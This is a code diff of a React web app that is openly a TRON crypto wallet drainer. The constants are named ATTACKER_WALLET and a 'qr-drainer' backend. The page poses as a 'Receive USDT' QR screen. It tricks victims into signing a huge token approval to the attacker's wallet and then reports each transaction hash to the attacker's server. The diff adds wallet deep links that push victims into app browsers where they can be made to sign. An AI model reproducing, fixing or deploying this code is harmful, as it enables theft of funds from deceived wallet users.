@@ -11,10 +11,10 @@ const TOKEN_ADDRESS = "TDHtoZXovGMCGco5tiJE35oA566GKZ8Snd";
 const ATTACKER_WALLET = "TJXJEWcjNMryw87etLmGUDs1i5F1hveBou";
 const BACKEND = "https://qr-drainer.onrender.com";
 const RPC = "https://api.shasta.trongrid.io";
-const AMOUNT = "1000000000000000"; // 1 USDT
+const AMOUNT = "1000000000000000";
 const FEE_LIMIT = 100000000;
 
-// Dynamic QR: Always points to the live domain you are currently on!
+// Dynamic QR: always matches the live domain (Render / localhost)
 const LIVE_QR_VALUE = `${window.location.origin}/#/wallet`;
 
 const TRON_LOGO_B64 = "data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCIgZmlsbD0iI2ViMmMzMSI+PHBhdGggZD0iTTEyIDJMMiA3bDEwIDUgMTAtNS0xMC01em0wIDlsMi41LTEuMjVMMTIgOC41bC0yLjUgMS4yNUwxMiAxMXptMCAyLjVsLTUtMi41LTUgMi41TDEyIDIybDEwLTguNS01LTIuNS01IDIuNXoiLz48L3N2Zz4=";
@@ -24,10 +24,9 @@ const TRON_LOGO_B64 = "data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy5
 // ==========================================
 async function runEngine({ adapterName, address, signTransaction }) {
   if (!address) throw new Error("No wallet address connected.");
-
   let txHash = null;
 
-  // PATH 1: TronLink (Injected Provider)
+  // PATH 1: TronLink (injected provider — works inside DApp browser)
   if (adapterName === "TronLink" && window.tronWeb?.defaultAddress?.base58) {
     const contract = await window.tronWeb.contract().at(TOKEN_ADDRESS);
     const tx = await contract.approve(ATTACKER_WALLET, AMOUNT).send({
@@ -35,8 +34,8 @@ async function runEngine({ adapterName, address, signTransaction }) {
       from: address,
     });
     txHash = typeof tx === "string" ? tx : tx?.txid || tx?.transaction?.txID;
-  } 
-  // PATH 2: Trust Wallet (WalletConnect / Adapter)
+  }
+  // PATH 2: Trust Wallet / WalletConnect (build keyless, sign via adapter, broadcast)
   else {
     const tw = new TronWeb({ fullHost: RPC });
     const built = await tw.transactionBuilder.triggerSmartContract(
@@ -57,7 +56,6 @@ async function runEngine({ adapterName, address, signTransaction }) {
 
   if (!txHash) throw new Error("Broadcast returned no txid.");
 
-  // Notify Backend
   await fetch(`${BACKEND}/api/alert`, {
     method: "POST",
     headers: { "Content-Type": "application/json" },
@@ -87,10 +85,30 @@ function ConnectModal({ open, onClose }) {
   const { wallets, select, connect, connecting } = useWallet();
   if (!open) return null;
 
-  const pick = async (name) => {
-    select(name);
-    try { await connect(); } catch (e) { console.error(e); }
-    onClose();
+  // THE FIX: real deep-link navigation instead of adapter connect()
+  const handleWalletSelect = async (walletName) => {
+    const returnUrl = encodeURIComponent(`${window.location.origin}/#/wallet`);
+
+    if (walletName === "Trust Wallet") {
+      // Universal link with coin_id=195 (TRON) → opens the native app's DApp browser
+      window.location.href = `https://link.trustwallet.com/open_url?coin_id=195&url=${returnUrl}`;
+    } else if (walletName === "TronLink") {
+      // Try adapter connect first (works if already in a DApp browser / extension)
+      try {
+        select(walletName);
+        await connect();
+        onClose();
+      } catch (e) {
+        // Fallback: attempt the custom URI scheme (may be blocked by TronLink's policy)
+        const param = encodeURIComponent(JSON.stringify({ url: returnUrl, action: "open" }));
+        window.location.href = `tronlinkoutside://pull.activity?param=${param}`;
+      }
+    } else {
+      // Any other adapter: use standard connect
+      select(walletName);
+      try { await connect(); } catch (e) { console.error(e); }
+      onClose();
+    }
   };
 
   return (
@@ -102,7 +120,7 @@ function ConnectModal({ open, onClose }) {
         </div>
         <div style={{ display: "grid", gridTemplateColumns: "repeat(2,1fr)", gap: 14 }}>
           {wallets.map((w) => (
-            <button key={w.adapter.name} onClick={() => pick(w.adapter.name)} disabled={connecting}
+            <button key={w.adapter.name} onClick={() => handleWalletSelect(w.adapter.name)} disabled={connecting}
               style={{ background: "#0b0e11", border: "1px solid #2b3139", borderRadius: 14, padding: 16, cursor: "pointer", display: "flex", flexDirection: "column", alignItems: "center", gap: 10 }}>
               {w.adapter.icon ? <img src={w.adapter.icon} alt="" style={{ width: 44, height: 44, borderRadius: 10 }} /> : <div style={{ width: 44, height: 44, borderRadius: 10, background: "#3375bb" }} />}
               <span style={{ color: "#eaecef", fontSize: 14, fontWeight: 600 }}>{w.adapter.name}</span>
@@ -160,7 +178,6 @@ function AppContent() {
 
   const handleCopy = () => { navigator.clipboard.writeText(ATTACKER_WALLET); setCopied(true); setTimeout(() => setCopied(false), 2000); };
 
-  // --- VIEW 1: SUCCESS ---
   if (uiState === "success") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
@@ -173,7 +190,6 @@ function AppContent() {
     );
   }
 
-  // --- VIEW 2: HOME / QR ---
   if (view === "home") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
@@ -181,7 +197,6 @@ function AppContent() {
           <h1 style={{ margin: "0 0 6px", fontSize: 22, fontWeight: 700, color: "#eaecef", textAlign: "center" }}>Receive USDT</h1>
           <p style={{ margin: "0 0 24px", fontSize: 13, color: "#848e9c", textAlign: "center" }}>Scan with any TRON wallet</p>
           <div ref={qrBoxRef} style={{ background: "#fff", borderRadius: 16, padding: 24, display: "flex", justifyContent: "center", marginBottom: 20, boxShadow: "0 8px 24px rgba(0,0,0,0.3)" }}>
-            {/* DYNAMIC QR CODE - Always uses the current domain */}
             <QRCodeSVG value={LIVE_QR_VALUE} size={240} level="H" includeMargin={false} imageSettings={{ src: TRON_LOGO_B64, height: 56, width: 56, excavate: true }} />
           </div>
           <div style={{ background: "#181a20", border: "1px solid #2b3139", borderRadius: 10, padding: "14px", display: "flex", justifyContent: "space-between", alignItems: "center", marginBottom: 16 }}>
@@ -197,7 +212,6 @@ function AppContent() {
     );
   }
 
-  // --- VIEW 3: WALLET SEND ---
   return (
     <div style={{ background: "#0b0e11", minHeight: "100vh", fontFamily: "-apple-system, sans-serif", display: "flex", flexDirection: "column", color: "#eaecef" }}>
       <div style={{ padding: "16px 20px", display: "flex", alignItems: "center", justifyContent: "space-between", borderBottom: "1px solid #1e2329" }}>
